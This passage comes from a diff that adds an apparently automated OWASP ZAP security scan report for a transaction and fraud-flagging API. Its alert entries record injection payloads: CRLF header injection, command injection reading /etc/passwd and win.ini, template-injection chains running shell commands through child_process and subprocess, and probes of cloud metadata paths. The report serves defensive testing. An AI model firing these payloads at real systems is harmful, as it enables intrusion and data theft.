+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"any?\\nSet-cookie: Tamper=13bfff9d-5d36-4835-ae0a-540380e94874\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2235",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"any?\\r\\nSet-cookie: Tamper=13bfff9d-5d36-4835-ae0a-540380e94874\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2248",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"any?\\r\\nSet-cookie: Tamper=13bfff9d-5d36-4835-ae0a-540380e94874\\r\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2240",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"any\\nSet-cookie: Tamper=13bfff9d-5d36-4835-ae0a-540380e94874\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2234",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"any\\r\\nSet-cookie: Tamper=13bfff9d-5d36-4835-ae0a-540380e94874\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2246",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"any\\r\\nSet-cookie: Tamper=13bfff9d-5d36-4835-ae0a-540380e94874\\r\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1170",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"cat \/etc\/passwd\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1208",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "254",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"http:\/\/\\\\3005422185631989925.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "39",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"http:\/\/www.google.com\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "35",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"http:\/\/www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "42",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"http:\/\/www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "38",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"http:\/\/www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "46",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"http:\/\/www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "238",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"https:\/\/3005422185631989925%2eowasp%2eorg\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "235",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"https:\/\/3005422185631989925.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "247",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"https:\/\/3005422185631989925.owasp.org\/?John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "252",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"https:\/\/\\\\3005422185631989925.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1030",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"response.write(201,219*942,875)\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2468",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"system-property('xsl:vendor')\/>\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1191",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "54",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"www.google.com\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "48",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "55",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "52",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "61",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1612",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj 2121*8642 zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1644",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj#set($x=5068*9011)${x}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1626",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj#{1577*5781}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1620",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj${1953*4018}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1640",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj<%=5507*5530%>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1648",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj<p th:text=\\\"${4362*5383}\\\"><\/p>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1628",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{#9377*1706}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1615",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{6278*3642}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1633",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{@9076*1767}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1650",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{@math key=\\\"7531\\\" method=\\\"multiply\\\" operand=\\\"2084\\\"\/}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1634",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{{3967*9615}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1654",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{{74110|add:52710}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1638",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{{=2852*7015}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1658",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"zj{{print \\\"5577\\\" \\\"3666\\\"}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1924",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"{system(\\\"sleep 15\\\")}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1903",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"{{= global.process.mainModule.require('child_process').execSync('sleep 15').toString() }}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1915",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"{{\\\"\\\".__class__.__mro__[1].__subclasses__()[157].__repr__.__globals__.get(\\\"__builtins__\\\").get(\\\"__import__\\\")(\\\"subprocess\\\").check_output(\\\"sleep 15\\\")}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1919",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"{{__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1911",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"{{range.constructor(\\\"return eval(\\\\\\\"global.process.mainModule.require('child_process').execSync('sleep 15').toString()\\\\\\\")\\\")()}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2134",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "36",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/resolve",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/resolve ()({action,note})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2132",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/resolve/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/resolve\/ ()({action,note})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "91",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "2131",
+							"uri": "http://transaction-service:8080/api/v1/transactions/",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/ ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1621",
+							"uri": "http://transaction-service:8080/computeMetadata/v1/",
+							"nodeName": "http:\/\/transaction-service:8080\/computeMetadata\/v1\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1610",
+							"uri": "http://transaction-service:8080/latest/meta-data/",
+							"nodeName": "http:\/\/transaction-service:8080\/latest\/meta-data\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1647",
+							"uri": "http://transaction-service:8080/metadata/instance",
+							"nodeName": "http:\/\/transaction-service:8080\/metadata\/instance ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1652",
+							"uri": "http://transaction-service:8080/metadata/v1",
+							"nodeName": "http:\/\/transaction-service:8080\/metadata\/v1 ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1629",
+							"uri": "http://transaction-service:8080/opc/v1/instance/",
+							"nodeName": "http:\/\/transaction-service:8080\/opc\/v1\/instance\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1635",
+							"uri": "http://transaction-service:8080/opc/v2/instance/",
+							"nodeName": "http:\/\/transaction-service:8080\/opc\/v2\/instance\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1657",
+							"uri": "http://transaction-service:8080/openstack/latest/meta_data.json",
+							"nodeName": "http:\/\/transaction-service:8080\/openstack\/latest\/meta_data.json ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						}
+					],
+					"count": "158",
+					"systemic": false,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "388",
+					"wascid": "20",
+					"sourceid": "3009"
+				},
+				{
+					"pluginid": "90022",
+					"alertRef": "90022",
+					"alert": "Application Error Disclosure",
+					"name": "Application Error Disclosure",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>This page contains an error/warning message that may disclose sensitive information like the location of the file that produced the unhandled exception. This information can be used to launch further attacks against the web application. The alert could be a false positive if the error message is found inside a documentation page.</p>",
+					"instances":[ 
+						{
+							"id": "1",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						}
+					],
+					"count": "1",
+					"systemic": false,
+					"solution": "<p>Review the source code of this page. Implement custom error pages. Consider implementing a mechanism to provide a unique error reference/identifier to the client (browser) while logging the details on the server side and not exposing them to the user.</p>",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "550",
+					"wascid": "13",
+					"sourceid": "9"
+				},
+				{
+					"pluginid": "90004",
+					"alertRef": "90004-1",
+					"alert": "Cross-Origin-Resource-Policy Header Missing or Invalid",
+					"name": "Cross-Origin-Resource-Policy Header Missing or Invalid",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>Cross-Origin-Resource-Policy header is an opt-in header designed to counter side-channels attacks like Spectre. Resource should be specifically set as shareable amongst different origins.</p>",
+					"instances":[ 
+						{
+							"id": "15",
+							"uri": "http://transaction-service:8080/api/v1/transactions/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"method": "DELETE",
+							"param": "Cross-Origin-Resource-Policy",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "5",
+							"uri": "http://transaction-service:8080/api/v1/transactions?clientId=zap-client-20260405201221",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions (clientId)",
+							"method": "GET",
+							"param": "Cross-Origin-Resource-Policy",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "10",
+							"uri": "http://transaction-service:8080/api/v1/transactions/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/8ed62dd6-83f1-4445-8968-b554728e9a0f",
+							"method": "GET",
+							"param": "Cross-Origin-Resource-Policy",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "11",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/resolve",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/resolve ()({action,note})",
+							"method": "POST",
+							"param": "Cross-Origin-Resource-Policy",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "6",
+							"uri": "http://transaction-service:8080/api/v1/transactions",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions ()({clientId,accountId,agentId,type,amount,date,status,country})",
+							"method": "POST",
+							"param": "Cross-Origin-Resource-Policy",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": ""
+						}
+					],
+					"count": "5",
+					"systemic": true,
+					"solution": "<p>Ensure that the application/web server sets the Cross-Origin-Resource-Policy header appropriately, and that it sets the Cross-Origin-Resource-Policy header to 'same-origin' for all web pages.</p><p>'same-site' is considered as less secured and should be avoided.</p><p>If resources must be shared, set the header to 'cross-origin'.</p><p>If possible, ensure that the end user uses a standards-compliant and modern web browser that supports the Cross-Origin-Resource-Policy header (https://caniuse.com/mdn-http_headers_cross-origin-resource-policy).</p>",
+					"otherinfo": "",
+					"reference": "<p>https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Cross-Origin-Embedder-Policy</p>",
+					"cweid": "693",
+					"wascid": "14",
+					"sourceid": "12"
+				},
+				{
+					"pluginid": "10023",
+					"alertRef": "10023",
+					"alert": "Information Disclosure - Debug Error Messages",
+					"name": "Information Disclosure - Debug Error Messages",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>The response appeared to contain common error messages returned by platforms such as ASP.NET, and Web-servers such as IIS and Apache. You can configure the list of common debug messages.</p>",
+					"instances":[ 
+						{
+							"id": "2",
+							"uri": "http://transaction-service:8080/api/v1/fraud/8ed62dd6-83f1-4445-8968-b554728e9a0f/flag",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/fraud\/8ed62dd6-83f1-4445-8968-b554728e9a0f\/flag ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						}
+					],
+					"count": "1",
+					"systemic": false,
+					"solution": "<p>Disable debugging messages before pushing to production.</p>",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "1295",
+					"wascid": "13",
+					"sourceid": "9"
+				},
+				{
+					"pluginid": "100000",
+					"alertRef": "100000",
+					"alert": "A Client Error response code was returned by the server",
+					"name": "A Client Error response code was returned by the server",
+					"riskcode": "0",
+					"confidence": "3",
+					"riskdesc": "Informational (High)",
